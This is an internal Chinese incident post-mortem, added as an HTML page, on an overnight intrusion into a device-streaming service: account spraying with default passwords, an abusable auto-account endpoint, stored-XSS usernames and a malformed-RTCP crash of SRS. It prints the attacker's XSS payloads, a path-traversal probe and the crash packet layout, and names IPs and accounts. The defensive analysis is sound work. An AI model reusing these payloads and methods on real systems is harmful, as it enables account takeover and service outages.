@@ -1,0 +1,322 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>11-03 夜间入侵复盘与漏洞演示（内部）</title>
+<style>
+  :root { --bg:#0f1720; --card:#16212d; --line:#263445; --txt:#d7e0ea; --dim:#8da2b8; --red:#ff6b6b; --yel:#ffcc66; --grn:#5ad18a; --blu:#5aa9ff; }
+  * { box-sizing: border-box; }
+  body { margin:0; font: 14px/1.65 -apple-system, "Segoe UI", "Microsoft YaHei", sans-serif; background:var(--bg); color:var(--txt); }
+  header { padding:28px 32px 18px; border-bottom:1px solid var(--line); }
+  h1 { margin:0 0 6px; font-size:22px; }
+  h2 { font-size:18px; margin:0 0 12px; }
+  h3 { font-size:15px; margin:18px 0 8px; color:var(--blu); }
+  .dim { color:var(--dim); }
+  main { max-width:1180px; margin:0 auto; padding:20px 24px 60px; }
+  nav { display:flex; flex-wrap:wrap; gap:8px; margin-top:12px; }
+  nav a { color:var(--blu); text-decoration:none; padding:3px 10px; border:1px solid var(--line); border-radius:14px; font-size:13px; }
+  section { background:var(--card); border:1px solid var(--line); border-radius:10px; padding:20px 22px; margin:18px 0; }
+  table { width:100%; border-collapse:collapse; font-size:13px; }
+  th, td { border-bottom:1px solid var(--line); padding:6px 8px; text-align:left; vertical-align:top; }
+  th { color:var(--dim); font-weight:600; }
+  .tag { display:inline-block; padding:0 8px; border-radius:10px; font-size:12px; }
+  .r { background:#4a1f24; color:var(--red); } .y { background:#4a3c1f; color:var(--yel); } .g { background:#1f4a32; color:var(--grn); } .b { background:#1f344a; color:var(--blu); }
+  code, pre { font-family: Consolas, "SFMono-Regular", monospace; font-size:12.5px; }
+  pre { background:#0b121a; border:1px solid var(--line); border-radius:8px; padding:10px 12px; overflow:auto; white-space:pre-wrap; word-break:break-all; }
+  .chain { display:flex; flex-wrap:wrap; align-items:stretch; gap:6px; }
+  .step { flex:1 1 150px; background:#0b121a; border:1px solid var(--line); border-radius:8px; padding:10px; }
+  .step b { display:block; margin-bottom:4px; }
+  .arrow { align-self:center; color:var(--dim); font-size:18px; }
+  .grid2 { display:grid; grid-template-columns:1fr 1fr; gap:14px; }
+  @media (max-width: 860px) { .grid2 { grid-template-columns:1fr; } }
+  .panel { background:#0b121a; border:1px solid var(--line); border-radius:8px; padding:12px; }
+  button { background:#22364c; color:var(--txt); border:1px solid #33506e; border-radius:6px; padding:6px 12px; cursor:pointer; font-size:13px; margin:2px 4px 2px 0; }
+  button:hover { background:#2b4561; }
+  button.danger { border-color:#6e3340; background:#3c1f27; }
+  input, select { background:#0b121a; color:var(--txt); border:1px solid var(--line); border-radius:6px; padding:5px 8px; font-size:13px; }
+  input[type=text] { width:100%; }
+  .row { display:flex; gap:8px; align-items:center; flex-wrap:wrap; margin:6px 0; }
+  .out { min-height:42px; }
+  .fake-dialog { border:1px solid #445; background:#fff; color:#222; border-radius:6px; padding:14px; margin-top:8px; }
+  .fake-dialog .t { font-weight:600; margin-bottom:6px; }
+  .alarm { border:1px solid var(--red); background:#2a1015; color:#ffd0d0; border-radius:6px; padding:10px; margin-top:8px; }
+  .ok { border:1px solid var(--grn); background:#10291c; color:#c9f3da; border-radius:6px; padding:10px; margin-top:8px; }
+  .acc-wrap { max-height:420px; overflow:auto; border:1px solid var(--line); border-radius:8px; }
+  .small { font-size:12px; }
+  .timeline td:first-child { white-space:nowrap; color:var(--yel); }
+</style>
+</head>
+<body>
+<header>
+  <h1>11-03 夜间入侵复盘与漏洞演示</h1>
+  <div class="dim">攻击来源 103.214.175.86（后来经阿里云 CDN 回源绕过 IP 封禁）。整理时间 2026-11-04。页面里所有「演示」都只在本页模拟，不连接任何服务器。</div>
+  <nav>
+    <a href="#sum">一句话结论</a><a href="#time">时间线</a><a href="#chain">攻击链路</a>
+    <a href="#v1">漏洞①子进程改密/建号</a><a href="#v2">漏洞②免登录查绑定</a><a href="#v3">漏洞③默认密码+不限次数</a>
+    <a href="#v4">漏洞④XSS 用户名</a><a href="#v5">漏洞⑤SRS 畸形 RTCP</a><a href="#got">拿到了什么</a><a href="#fix">修复情况</a><a href="#acc">被封账号</a>
+  </nav>
+</header>
+<main>
+
+<section id="sum">
+  <h2>一句话结论</h2>
+  <p>攻击者先用<b>不用登录的绑定查询接口</b>扫出几百个真实用户名，再拿后台「重置密码」留下的<b>默认密码 888888 / 123456</b> 不限次数地试，登进了 <b>31 个账号</b>（10 个 PC、21 个手机）；同时利用<b>「子进程自动修复」接口</b>随便建号、改 PC_ 账号的密码，建了 <b>224 个号</b>，其中 8 个用户名里塞了网页脚本，想等管理员在后台打开时<b>偷管理员的登录令牌</b>（这一步没成功）。另外它还发畸形 RTCP 包把 110 的 SRS 打崩了 9 次。</p>
+  <p><span class="tag g">没拿到</span> 总后台 / 子代理后台权限、数据库、配置文件、JWT 密钥、服务器 root。&nbsp;
+     <span class="tag r">拿到了</span> 31 个用户账号的登录、几百个用户名 / 昵称 / 设备号 / 绑定关系。&nbsp;
+     <span class="tag y">没查清</span> 有没有通过 SRS 看过画面（MediaMTX 上确认没看到）。</p>
+</section>
+
+<section id="time">
+  <h2>时间线（北京时间）</h2>
+  <table class="timeline">
+    <tr><th>时间</th><th>事件</th></tr>
+    <tr><td>11-03 22:40</td><td>开始扫 47 主服务器：PC 更新目录路径穿越（<code>/updatesoft/../etc/passwd</code>）、<code>/.git/config</code>、<code>/v3/api-docs</code>、各域名、10001–10004 端口。</td></tr>
+    <tr><td>22:44–23:18</td><td>在 110 的 MediaMTX 上开 278 个会话猜流名（test / live / admin / device_xxx / ../../etc），全部 401 或「没有这路流」。</td></tr>
+    <tr><td>22:51 起</td><td>用子进程「自愈」接口和注册接口批量建号：probeacct03、i153probe01、adminxx1、rootroot……</td></tr>
+    <tr><td>23:04–23:08</td><td>不带 token 往 110 SRS 推流 <code>live/t139</code>，发畸形 RTCP，SRS 断言崩溃 9 次（每次 systemd 5 秒拉起）。</td></tr>
+    <tr><td>23:48 起</td><td>直连 9999 对 415 个用户名爆破 PC 登录（2 万多次）；登进 10 个 PC 号（shiyong888888 绑 393 台手机、yyds11223344 绑 24 台）。</td></tr>
+    <tr><td>00:07:01–00:07:11</td><td>一秒一个，用 888888 / 123456 登进 21 个手机号（含第 5 级 boye888888、benben123）。</td></tr>
+    <tr><td>00:10–00:25</td><td>建 8 个用户名带脚本的 PC 号（<code>PC_&lt;script&gt;alert(1)&lt;/script&gt;</code>、<code>PC_&lt;img src=x onerror=alert(document.domain)&gt;</code>…），试 XSS。</td></tr>
+    <tr><td>00:18</td><td>一波异常请求把后端 docker 日志（150MB）冲掉。</td></tr>
+    <tr><td>00:1x–00:3x</td><td>我们在 5 台节点和 47 上封 IP；爆破子代理登录 592 次（全失败）。</td></tr>
+    <tr><td>01:19</td><td>上线漏洞①修复（子进程不能改密 / 乱建号、PC 登录查封禁）；封 155 个攻击号、31 个被登账号改密。</td></tr>
+    <tr><td>01:28–01:55</td><td>换路：经 CDN（api.jinfenghuang.vip）回源绕过 IP 封禁，每秒 1 次爆破子代理登录约 1500 次（全失败）。</td></tr>
+    <tr><td>02:33</td><td>上线登录失败限制、绑定接口加权限、停用 /login/simple、重置密码必须手输；之后它的 IP 被自动封了 3 次。</td></tr>
+    <tr><td>02:44–02:48</td><td>5 台 SRS 打 RTCP 越界补丁（110 断 7 秒）。</td></tr>
+    <tr><td>11-04 09:41</td><td>又注册了一个手机号 <code>i818dh3m84yuy</code>（命名同昨晚 i153probe01 / i227…），从没登录。</td></tr>
+    <tr><td>10:1x–10:3x</td><td>封 69 个没登录过的攻击号；Redis 5733 只放 Docker 内网；修 XSS；6 台服务器上 fail2ban。</td></tr>
+  </table>
+</section>
+
+<section id="chain">
+  <h2>攻击链路</h2>
+  <div class="chain">
+    <div class="step"><b>① 侦察</b>扫接口文档、目录、端口、域名；知道了有哪些接口</div><div class="arrow">→</div>
+    <div class="step"><b>② 拿用户名</b>免登录的 <code>/api/binding/devices</code>、<code>online-status</code> 返回绑定的手机账号、昵称、设备号</div><div class="arrow">→</div>
+    <div class="step"><b>③ 撞默认密码</b>888888 / 123456，登录不限次数 → 31 个账号</div><div class="arrow">→</div>
+    <div class="step"><b>④ 建号 / 抢号</b>子进程「自愈」：账号不存在就建、存在就把密码改成请求里的 → 224 个号</div><div class="arrow">→</div>
+    <div class="step"><b>⑤ 想提权</b>用户名塞脚本，等管理员在后台打开 → 偷管理员令牌 → 变成总后台管理员（没成功）</div>
+  </div>
+  <p class="dim small">另一条线：⑥ 直接往 SRS 发畸形 RTCP 包打崩流媒体（拒绝服务），跟账号无关。</p>
+</section>
+
+<section id="v1">
+  <h2>漏洞① 子进程登录能改密码、随便建号 <span class="tag g">01:19 已修</span></h2>
+  <p>PC 软件的后台小程序 zjc_worker 登录时带 <code>clientType=subprocess</code>，用户名是本机设备号 <code>PC_xxxxxxxxxxxxxxxx</code>、密码固定 123456。后端原来的「自愈」逻辑：<b>账号不存在就新建；存在但密码对不上，就把服务器上的密码改成请求里带的</b>——而且不核实请求是不是来自我们的软件、用户名是不是本机设备号。</p>
+  <div class="grid2">
+    <div class="panel">
+      <div class="row"><label>用户名</label><input type="text" id="v1u" value="PC_167E9D5E8A6CA278"></div>
+      <div class="row"><label>请求里的密码</label><input type="text" id="v1p" value="hacker666"></div>
+      <div class="row"><label>pcDeviceId</label><input type="text" id="v1d" value="PC_AAAAAAAAAAAAAAAA"></div>
+      <div class="row"><button class="danger" onclick="v1('old')">按修复前的后端处理</button><button onclick="v1('new')">按修复后的后端处理</button><button onclick="v1reset()">重置模拟库</button></div>
+      <div class="small dim">也可以把用户名改成 <code>PC_&lt;script&gt;alert(1)&lt;/script&gt;</code> 试试「建号」。</div>
+    </div>
+    <div class="panel"><div class="small dim">模拟数据库</div><pre id="v1db"></pre><div id="v1out" class="out"></div></div>
+  </div>
+</section>
+
+<section id="v2">
+  <h2>漏洞② 不用登录就能查绑定（用户名、设备号泄露） <span class="tag g">02:33 已修</span></h2>
+  <p>老版 PC 查设备列表时故意不带登录令牌，后端就把 <code>/api/binding/**</code> 整个放开。结果任何人给一个 PC 账号名，就能拿到它绑定的所有手机的账号、昵称、设备号、在线状态；<code>/online-status</code> 一次能传一批账号。攻击者试过的 114 个真实账号里有 110 个都在绑定表里。拿到设备号以后，手机端「一机一码」校验也就形同虚设（设备号是客户端自己报的，硬件密钥校验 <code>device.hwkey.required=false</code>）。</p>
+  <div class="grid2">
+    <div class="panel"><div class="small dim">修复前：GET /api/binding/devices?controlUsername=shiyong888888（不带 token）</div>
+<pre>{ "count": 393, "devices": [
+  { "deviceUsername": "cj6666666", "deviceNickname": "…", "deviceId": "6A2E…", "online": true },
+  { "deviceUsername": "kkkbbb933", "deviceNickname": "…", "deviceId": "9F01…", "online": false },
+  … 共 393 条 ] }</pre></div>
+    <div class="panel"><div class="small dim">修复后：必须是本人 token，或这个 IP 7 天内用这个账号登录成功过</div>
+<pre>HTTP 403
+{ "error": "请重新登录后再查看设备列表" }</pre>
+    <div class="small dim">今早统计：被拒 26 次，14 次是攻击者；正常 PC 只在登录那一分钟被拒一次，登录后正常。</div></div>
+  </div>
+</section>
+
+<section id="v3">
+  <h2>漏洞③ 默认密码 888888 + 登录不限次数 <span class="tag g">02:33 已修（限次数 / 重置必须手输）</span></h2>
+  <p>总后台和代理「重置密码」原来一律重置成 888888（一级、二级都是），很多人之后不改。全库手机端 3205 个号里 <b>907 个还是 888888</b>（付费 197 个），PC 端 2546 个是 123456（多数是 PC_ 子进程号，设计如此）。登录接口原来没有失败次数限制，<code>/login/simple</code> 还不验设备、不写日志。</p>
+  <div class="panel">
+    <div class="row"><button class="danger" onclick="v3('old')">模拟：修复前，拿 888888 / 123456 喷 40 个号</button><button onclick="v3('new')">模拟：修复后（同 IP 8 个账号失败 → 封 30 分钟）</button></div>
+    <pre id="v3out" class="out"></pre>
+  </div>
+</section>
+
+<section id="v4">
+  <h2>漏洞④ 用户名塞脚本（存储型 XSS）——攻击者想怎么提权 <span class="tag g">10:2x 已修</span></h2>
+  <p><b>是故意的。</b>正常注册的用户名只能是字母、数字、下划线、横线；但借漏洞①，攻击者绕过校验建了 8 个 PC 号，用户名就是网页脚本：</p>
+  <pre>PC_&lt;script&gt;alert(1)&lt;/script&gt;
+PC_&lt;img src=x onerror=alert(1)&gt;
+PC_&lt;svg/onload=alert(1)&gt;
+PC_"&gt;&lt;img src=x&gt;
+PC_';alert(1);//
+PC_&lt;b&gt;x&lt;/b&gt;
+PC_i529img&lt;svg/onload=alert(1)&gt;AA
+PC_i529V&lt;img src=x onerror=alert(document.domain)&gt;</pre>
+  <p><b>提权链路：</b>管理员在总后台打开含这个用户名的、按 HTML 渲染的地方 → 脚本在<b>管理员的浏览器</b>里执行 → 读到浏览器里存的管理员登录令牌（总后台把 token 放在 <code>localStorage</code>） → 发给攻击者 → 攻击者 24 小时内就是总后台管理员：能看 / 改所有用户、代理、激活码、系统配置、节点。<code>alert(document.domain)</code> 就是在探「脚本是不是在我们后台域名下执行」。</p>
+  <p><b>为什么没成功：</b>两个后台显示昵称、用户名默认都会转义；唯一按 HTML 拼用户名的是「用户管理 → 推流方式」确认框，而这个菜单只对<b>手机账号</b>显示，那 8 个都是 PC 号，点不到。攻击者对总后台接口的请求全是 400 / 403 / 404，总后台登录成功的 IP 都是我们自己的。今早已把这一处改成先转义。</p>
+  <div class="grid2">
+    <div class="panel">
+      <div class="small dim">本页模拟管理员浏览器：localStorage 里放了一个<b>假的</b>演示令牌</div>
+      <div class="row"><input type="text" id="v4u"></div>
+      <div class="row">
+        <button class="danger" onclick="v4('old')">修复前：把用户名拼进 HTML 弹框</button>
+        <button onclick="v4('new')">修复后：先转义再拼</button>
+        <button onclick="v4preset(0)">换成 &lt;script&gt; 版</button>
+        <button onclick="v4preset(1)">换成 &lt;img onerror&gt; 版</button>
+      </div>
+      <div id="v4dlg"></div>
+    </div>
+    <div class="panel"><div class="small dim">攻击者能收到什么</div><div id="v4out" class="out dim small">（还没执行）</div>
+      <p class="small dim">注意：<code>&lt;script&gt;</code> 通过 innerHTML 插进去浏览器不会执行，所以攻击者同时试了 <code>&lt;img onerror&gt;</code>、<code>&lt;svg onload&gt;</code> 这些会执行的写法。</p></div>
+  </div>
+</section>
+
+<section id="v5">
+  <h2>漏洞⑤ SRS 畸形 RTCP 越界崩溃（拒绝服务） <span class="tag g">02:44–02:48 已修</span></h2>
+  <p>SRS 6.0.184 解析 RTCP 包时不检查长度，读越界直接断言退出（上游安全公告 GHSA-qr8h-p53p-x564，6.0.194 修复）。攻击者不带 token 往 <code>webrtc://110.42.9.179/live/t139</code> 推流（当时后端不强制推流 token、也不限 app），建立会话后发长度字段为 0 / 截断的 RTCP，SRS 整个进程崩溃，所有 SRS 推流和观看断开。已在 5 台节点打官方补丁（畸形包丢弃、不再崩溃），后端只放行 app=tenantA，一键部署工具也改成从已打补丁的 110 同步源码。</p>
+<pre>RTCP 头：V=2 | RC | PT=203(BYE) | length=0   ← 长度 0，payload 长度算成负数
+旧代码：buffer-&gt;read_bytes(payload_, payload_len_)  → srs_assert 失败 → abort
+新代码：if (header_.length &lt; 1) return error("require length for ssrc")  → 丢包，继续服务</pre>
+</section>
+
+<section id="got">
+  <h2>攻击者拿到了什么 / 没拿到什么</h2>
+  <table>
+    <tr><th>项目</th><th>结果</th><th>依据</th></tr>
+    <tr><td>31 个用户账号的登录</td><td><span class="tag r">拿到</span></td><td>10 个 PC（shiyong888888 绑 393 台、yyds11223344 绑 24 台）+ 21 个手机（含第 5 级）。已全部改随机密码；他手里的旧令牌最晚 11-05 00:24 过期。</td></tr>
+    <tr><td>用户名 / 昵称 / 设备号 / 绑定关系</td><td><span class="tag r">拿到一批</span></td><td>免登录绑定接口 + 登进的 PC 号返回的绑定列表；已加权限。</td></tr>
+    <tr><td>建号</td><td><span class="tag r">建了 224 个</span></td><td>全部封禁、锁密码、删了互绑关系，有备份可恢复。</td></tr>
+    <tr><td>手机画面（MediaMTX / SRT 直推）</td><td><span class="tag g">没看到</span></td><td>110 上 278 个会话全是 401 或「没有这路流」，没有一条「正在读取」；其它节点没有记录。</td></tr>
+    <tr><td>手机画面（SRS）</td><td><span class="tag y">没法完全排除</span></td><td>SRS 日志只记警告，回调日志被冲掉。</td></tr>
+    <tr><td>总后台 / 子代理后台</td><td><span class="tag g">没拿到</span></td><td>总后台约 1200 次、子代理 2700 次以上（含经 CDN 的约 1500 次）全部失败；15 个代理 + 管理员密码不在常见弱密码里；总后台接口请求全是 400 / 403 / 404。</td></tr>
+    <tr><td>数据库、配置文件、JWT 密钥</td><td><span class="tag g">没拿到</span></td><td><code>/.env</code>、<code>/application.yml</code> 返回的是后台首页 HTML（460 / 488 字节）；JWT 密钥是独立 128 位的；仓库私有。</td></tr>
+    <tr><td>服务器 root</td><td><span class="tag g">没拿到</span></td><td>47 的 SSH 成功登录只有我们自己的两个出口 IP。</td></tr>
+    <tr><td>SRS 服务</td><td><span class="tag r">打崩 9 次</span></td><td>23:04–23:08，已打补丁。</td></tr>
+  </table>
+</section>
+
+<section id="fix">
+  <h2>修复情况</h2>
+  <table>
+    <tr><th>项目</th><th>状态</th></tr>
+    <tr><td>5 台节点 + 47 封 103.214.175.86（47 开机 / Docker 重启自动加回）</td><td><span class="tag g">已上线</span></td></tr>
+    <tr><td>子进程不能改密码、不能乱建号；PC 登录查封禁</td><td><span class="tag g">01:19 上线</span></td></tr>
+    <tr><td>登录失败次数限制（同 IP 8 个账号 / 60 次封 30 分钟，同账号 10 次锁 15 分钟，经 CDN 按真实 IP）</td><td><span class="tag g">02:33 上线</span></td></tr>
+    <tr><td>绑定接口必须本人；停用 /login/simple；SRS 回调只放 tenantA；重置密码必须手输、拒弱密码</td><td><span class="tag g">02:33 上线</span></td></tr>
+    <tr><td>5 台 SRS 打 RTCP 补丁；一键部署从 110 同步并强制检查补丁</td><td><span class="tag g">已完成</span></td></tr>
+    <tr><td>224 个攻击号封禁；31 个被登账号改随机密码</td><td><span class="tag g">已完成</span></td></tr>
+    <tr><td>XSS：推流方式确认框转义用户名</td><td><span class="tag g">10:2x 上线</span></td></tr>
+    <tr><td>Redis 5733 只放 Docker 内网（外网本来被安全组挡住）</td><td><span class="tag g">已完成</span></td></tr>
+    <tr><td>6 台服务器 fail2ban（10 分钟 5 次封 1 小时，一天被封 3 次封 7 天）</td><td><span class="tag g">已生效</span></td></tr>
+    <tr><td>总后台「安全防护 → SSH 防爆破」可配置（后端 4feb9c0 + 总后台 f584729）</td><td><span class="tag y">待部署</span></td></tr>
+    <tr><td>注册接口限频（攻击者今早 09:41 还经 CDN 注册了 i818dh3m84yuy）</td><td><span class="tag r">未做</span></td></tr>
+    <tr><td>令牌作废机制、CDN 回源密钥头 + 9999 不对公网、清理明文密码、硬件密钥校验、存量 888888</td><td><span class="tag r">未做</span></td></tr>
+  </table>
+</section>
+
+<section id="acc">
+  <h2>被封账号名单</h2>
+  <div class="row">
+    <select id="accf" onchange="renderAcc()">
+      <option value="all">全部</option><option value="155">昨晚封的（攻击期间建、登录过）</option>
+      <option value="69">今早封的 69 个（从没登录）</option><option value="today">今早新发现（未封）</option>
+    </select>
+    <input type="text" id="accq" placeholder="搜索账号" oninput="renderAcc()" style="width:220px">
+    <span id="acccnt" class="dim small"></span>
+  </div>
+  <div class="acc-wrap"><table><thead><tr><th>#</th><th>账号（原样文本显示）</th><th>类型</th><th>注册时间</th><th>批次</th></tr></thead><tbody id="acctb"></tbody></table></div>
+</section>
+
+</main>
+<script>
+/* 被封账号（用户名里有攻击者的脚本串，下面一律用 textContent 当纯文本显示） */
+const ACCOUNTS = [{"id":"8307","username":"testagent01","type":"VIP_VIEW","created":"11-03 22:51","batch":"155"},{"id":"8310","username":"probeacct03","type":"VIP_CONTROL","created":"11-03 22:54","batch":"155"},{"id":"8311","username":"zqxvbnm1","type":"VIP_VIEW","created":"11-03 22:59","batch":"155"},{"id":"8312","username":"zzqx7k2m","type":"VIP_VIEW","created":"11-03 22:59","batch":"69"},{"id":"8313","username":"adminxx1","type":"VIP_VIEW","created":"11-03 23:00","batch":"69"},{"id":"8314","username":"xadminx1","type":"VIP_VIEW","created":"11-03 23:00","batch":"69"},{"id":"8315","username":"adminadm","type":"VIP_VIEW","created":"11-03 23:00","batch":"69"},{"id":"8316","username":"rootxx11","type":"VIP_VIEW","created":"11-03 23:00","batch":"69"},{"id":"8317","username":"rootroot","type":"VIP_VIEW","created":"11-03 23:00","batch":"69"},{"id":"8318","username":"phoenixx","type":"VIP_VIEW","created":"11-03 23:00","batch":"69"},{"id":"8319","username":"zzqx7k2n","type":"VIP_VIEW","created":"11-03 23:00","batch":"69"},{"id":"8320","username":"bijinlong","type":"VIP_VIEW","created":"11-03 23:01","batch":"69"},{"id":"8321","username":"jinlong123","type":"VIP_VIEW","created":"11-03 23:01","batch":"69"},{"id":"8322","username":"adminzz9","type":"VIP_VIEW","created":"11-03 23:01","batch":"69"},{"id":"8323","username":"i153probe01","type":"VIP_CONTROL","created":"11-03 23:01","batch":"155"},{"id":"8324","username":"jinfenghzz9","type":"VIP_VIEW","created":"11-03 23:01","batch":"69"},{"id":"8325","username":"147258yqzz9","type":"VIP_VIEW","created":"11-03 23:01","batch":"69"},{"id":"8326","username":"yqlandrozz9","type":"VIP_VIEW","created":"11-03 23:01","batch":"69"},{"id":"8327","username":"phoenixzz9","type":"VIP_VIEW","created":"11-03 23:01","batch":"69"},{"id":"8328","username":"managerzz9","type":"VIP_VIEW","created":"11-03 23:02","batch":"69"},{"id":"8329","username":"root0001zz9","type":"VIP_VIEW","created":"11-03 23:02","batch":"69"},{"id":"8330","username":"agent001zz9","type":"VIP_VIEW","created":"11-03 23:02","batch":"69"},{"id":"8331","username":"agent888zz9","type":"VIP_VIEW","created":"11-03 23:02","batch":"69"},{"id":"8332","username":"admin001zz9","type":"VIP_VIEW","created":"11-03 23:02","batch":"69"},{"id":"8333","username":"admin888zz9","type":"VIP_VIEW","created":"11-03 23:02","batch":"69"},{"id":"8334","username":"jfhadminzz9","type":"VIP_VIEW","created":"11-03 23:02","batch":"69"},{"id":"8335","username":"supportzz9","type":"VIP_VIEW","created":"11-03 23:02","batch":"69"},{"id":"8336","username":"customerzz9","type":"VIP_VIEW","created":"11-03 23:02","batch":"69"},{"id":"8337","username":"yql001zz9","type":"VIP_VIEW","created":"11-03 23:02","batch":"69"},{"id":"8338","username":"10001zz9","type":"VIP_VIEW","created":"11-03 23:02","batch":"69"},{"id":"8339","username":"999999zz9","type":"VIP_VIEW","created":"11-03 23:02","batch":"69"},{"id":"8340","username":"q164benign01","type":"VIP_CONTROL","created":"11-03 23:06","batch":"155"},{"id":"8341","username":"q164nickb01","type":"VIP_CONTROL","created":"11-03 23:06","batch":"69"},{"id":"8342","username":"q164onerror1","type":"VIP_CONTROL","created":"11-03 23:06","batch":"69"},{"id":"8343","username":"q164srcnick3","type":"VIP_CONTROL","created":"11-03 23:06","batch":"69"},{"id":"8344","username":"qaw140x1","type":"VIP_VIEW","created":"11-03 23:07","batch":"155"},{"id":"8345","username":"probe125dev","type":"VIP_VIEW","created":"11-03 23:07","batch":"155"},{"id":"8346","username":"devprobe92","type":"VIP_VIEW","created":"11-03 23:11","batch":"69"},{"id":"8347","username":"i153dev02","type":"VIP_VIEW","created":"11-03 23:11","batch":"155"},{"id":"8348","username":"phoenix06x","type":"VIP_VIEW","created":"11-03 23:14","batch":"69"},{"id":"8349","username":"admin1237x","type":"VIP_VIEW","created":"11-03 23:14","batch":"69"},{"id":"8350","username":"qaadm140x1b","type":"VIP_CONTROL","created":"11-03 23:14","batch":"155"},{"id":"8351","username":"yqladmin9x","type":"VIP_VIEW","created":"11-03 23:14","batch":"69"},{"id":"8352","username":"s1admin00x","type":"VIP_VIEW","created":"11-03 23:14","batch":"69"},{"id":"8353","username":"s2admin01x","type":"VIP_VIEW","created":"11-03 23:14","batch":"69"},{"id":"8354","username":"manager02x","type":"VIP_VIEW","created":"11-03 23:14","batch":"155"},{"id":"8355","username":"kefu00003x","type":"VIP_VIEW","created":"11-03 23:14","batch":"69"},{"id":"8356","username":"root00004x","type":"VIP_VIEW","created":"11-03 23:14","batch":"69"},{"id":"8357","username":"test00005x","type":"VIP_VIEW","created":"11-03 23:14","batch":"69"},{"id":"8358","username":"yqlturn26x","type":"VIP_VIEW","created":"11-03 23:14","batch":"69"},{"id":"8359","username":"YuQiLin27x","type":"VIP_VIEW","created":"11-03 23:14","batch":"69"},{"id":"8360","username":"support09x","type":"VIP_VIEW","created":"11-03 23:14","batch":"69"},{"id":"8361","username":"service00x","type":"VIP_VIEW","created":"11-03 23:14","batch":"69"},{"id":"8362","username":"q164agmass01","type":"VIP_CONTROL","created":"11-03 23:15","batch":"69"},{"id":"8363","username":"phoenix888","type":"VIP_VIEW","created":"11-03 23:16","batch":"69"},{"id":"8364","username":"guanliyuan","type":"VIP_VIEW","created":"11-03 23:16","batch":"69"},{"id":"8365","username":"gly001001","type":"VIP_VIEW","created":"11-03 23:16","batch":"69"},{"id":"8366","username":"eaf29ezbiq","type":"VIP_VIEW","created":"11-03 23:16","batch":"69"},{"id":"8367","username":"4m7a3oxsvm","type":"VIP_VIEW","created":"11-03 23:16","batch":"69"},{"id":"8368","username":"uwarlwxodv","type":"VIP_VIEW","created":"11-03 23:16","batch":"69"},{"id":"8369","username":"northwood9k","type":"VIP_VIEW","created":"11-03 23:16","batch":"69"},{"id":"8370","username":"zzq153dev","type":"VIP_VIEW","created":"11-03 23:17","batch":"155"},{"id":"8371","username":"i227ey65pp9ci6","type":"VIP_VIEW","created":"11-03 23:19","batch":"69"},{"id":"8372","username":"k9probe01","type":"VIP_VIEW","created":"11-03 23:20","batch":"155"},{"id":"8373","username":"k9probx2","type":"VIP_VIEW","created":"11-03 23:20","batch":"69"},{"id":"8374","username":"wurhjhas","type":"VIP_VIEW","created":"11-03 23:20","batch":"69"},{"id":"8375","username":"h3bz4n1t0","type":"VIP_VIEW","created":"11-03 23:20","batch":"69"},{"id":"8376","username":"ixzy9jh5lf","type":"VIP_VIEW","created":"11-03 23:20","batch":"69"},{"id":"8377","username":"ws4e7kz62t6w","type":"VIP_VIEW","created":"11-03 23:20","batch":"69"},{"id":"8378","username":"yyyyyyyy","type":"VIP_VIEW","created":"11-03 23:20","batch":"69"},{"id":"8379","username":"ssrf1793719223","type":"VIP_CONTROL","created":"11-03 23:20","batch":"155"},{"id":"8380","username":"zq212wydzzl","type":"VIP_CONTROL","created":"11-03 23:24","batch":"155"},{"id":"8381","username":"zq212bbbzzz","type":"VIP_CONTROL","created":"11-03 23:25","batch":"69"},{"id":"8382","username":"zq212cccddddeeefff","type":"VIP_CONTROL","created":"11-03 23:25","batch":"69"},{"id":"8383","username":"i211wwito2b1","type":"VIP_CONTROL","created":"11-03 23:26","batch":"155"},{"id":"8384","username":"qwx9rtyuzzz","type":"VIP_CONTROL","created":"11-03 23:26","batch":"155"},{"id":"8385","username":"zjcu1793719748","type":"VIP_CONTROL","created":"11-03 23:29","batch":"155"},{"id":"8387","username":"i279devx1","type":"VIP_VIEW","created":"11-03 23:32","batch":"155"},{"id":"8389","username":"zq279bdpia","type":"VIP_VIEW","created":"11-03 23:37","batch":"155"},{"id":"8390","username":"probe295ctl","type":"VIP_CONTROL","created":"11-03 23:42","batch":"155"},{"id":"8391","username":"probe357ctl","type":"VIP_CONTROL","created":"11-03 23:44","batch":"155"},{"id":"8393","username":"zzx98ed3ba3","type":"VIP_VIEW","created":"11-03 23:44","batch":"69"},{"id":"8394","username":"abcdefgh","type":"VIP_VIEW","created":"11-03 23:44","batch":"155"},{"id":"8395","username":"ctla48caa147a","type":"VIP_CONTROL","created":"11-03 23:45","batch":"69"},{"id":"8396","username":"ctlb4c945d16","type":"VIP_CONTROL","created":"11-03 23:45","batch":"155"},{"id":"8400","username":"byqe82e38","type":"VIP_VIEW","created":"11-03 23:47","batch":"69"},{"id":"8401","username":"bysb33e31","type":"VIP_VIEW","created":"11-03 23:48","batch":"69"},{"id":"8402","username":"byt37395d","type":"VIP_VIEW","created":"11-03 23:48","batch":"69"},{"id":"8403","username":"probe386c1793720967","type":"VIP_CONTROL","created":"11-03 23:49","batch":"155"},{"id":"8404","username":"p3860_1793720982","type":"VIP_CONTROL","created":"11-03 23:49","batch":"155"},{"id":"8405","username":"p3861_1793720982","type":"VIP_CONTROL","created":"11-03 23:49","batch":"155"},{"id":"8406","username":"vld6d30fe48","type":"VIP_VIEW","created":"11-03 23:49","batch":"69"},{"id":"8407","username":"p3862_1793720982","type":"VIP_CONTROL","created":"11-03 23:49","batch":"155"},{"id":"8408","username":"p3863_1793720982","type":"VIP_CONTROL","created":"11-03 23:49","batch":"155"},{"id":"8409","username":"p3864_1793720982","type":"VIP_CONTROL","created":"11-03 23:49","batch":"155"},{"id":"8410","username":"valid123","type":"VIP_VIEW","created":"11-03 23:49","batch":"69"},{"id":"8411","username":"p3865_1793720982","type":"VIP_CONTROL","created":"11-03 23:50","batch":"155"},{"id":"8412","username":"p3866_1793720982","type":"VIP_CONTROL","created":"11-03 23:50","batch":"155"},{"id":"8413","username":"p3867_1793720982","type":"VIP_CONTROL","created":"11-03 23:50","batch":"155"},{"id":"8414","username":"p3868_1793720982","type":"VIP_CONTROL","created":"11-03 23:50","batch":"155"},{"id":"8415","username":"p3869_1793720982","type":"VIP_CONTROL","created":"11-03 23:50","batch":"155"},{"id":"8416","username":"p38610_1793720982","type":"VIP_CONTROL","created":"11-03 23:50","batch":"155"},{"id":"8417","username":"p38611_1793720982","type":"VIP_CONTROL","created":"11-03 